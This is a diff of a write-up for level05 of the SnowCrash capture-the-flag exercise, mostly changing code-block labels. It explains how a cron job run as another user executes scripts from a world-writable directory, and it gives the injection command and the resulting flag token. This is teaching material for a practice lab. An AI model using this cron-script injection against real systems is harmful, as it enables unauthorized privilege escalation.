@@ -1,6 +1,6 @@
 # Abstract
 
-```shell
+```console
 level05@SnowCrash:~$ echo "getflag > /tmp/file" > /opt/openarenaserver/script.sh
 level05@SnowCrash:~$ cat /tmp/file
 Check flag.Here is your token : viuaaale9huek52boumoomioc
@@ -12,16 +12,17 @@ Check flag.Here is your token : viuaaale9huek52boumoomioc
 
 ## Initial indications
 
-```shell
+```console
 level05@SnowCrash:~$ ls -l
 total 0
 ```
 
-```shell
+```console
 level05@SnowCrash:~$ find / -user flag05 -print 2>/dev/null
 /usr/sbin/openarenaserver
 /rofs/usr/sbin/openarenaserver
 ```
+
 There is no file to explore in the home folder, but the `find` commands shows that there is a file `/usr/sbin/openarenaserver` that is owned by user _flag05_.
 
 `/rofs` is a read-only filesystem that allows you to create a read-only mountpoint of a read-write directory on your system. [[1]](https://launchpad.net/ubuntu/trusty/+package/rofs), [[2]](https://manpages.ubuntu.com/manpages/trusty/man1/rofs.1.html)
@@ -29,6 +30,7 @@ There is no file to explore in the home folder, but the `find` commands shows th
 ## Further indications
 
 In addition, upon login we are greeted by message: `You have new mail.`. The content of such mails can be displayed in terminal by calling the command `less $MAIL`. [[3]](https://superuser.com/questions/306163/what-is-the-you-have-new-mail-message-in-linux-unix).
+
 ```shell
 */2 * * * * su -c "sh /usr/sbin/openarenaserver" - flag05
 ```
@@ -43,7 +45,7 @@ There is a job, that runs every second minute [[5]](https://crontab.guru/every-2
 
 Therefore let us take a closer look at the script file.
 
-```shell
+```console
 level05@SnowCrash:~$ ls -lah /usr/sbin/openarenaserver
 -rwxr-x---+ 1 flag05 flag05 94 Mar  5  2016 /usr/sbin/openarenaserver
 ```
@@ -76,6 +78,7 @@ To summarize the script: it will execute every script in the folder `/opt/openar
 ## Command injection via cron and shell script
 
 Our next step is to check content and permissions on `/opt/openarenaserver/*` with `ls -lah`
+
 ```shell
 drwxrwxr-x+ 2 root root  40 Dec  1 02:31 openarenaserver
 ```
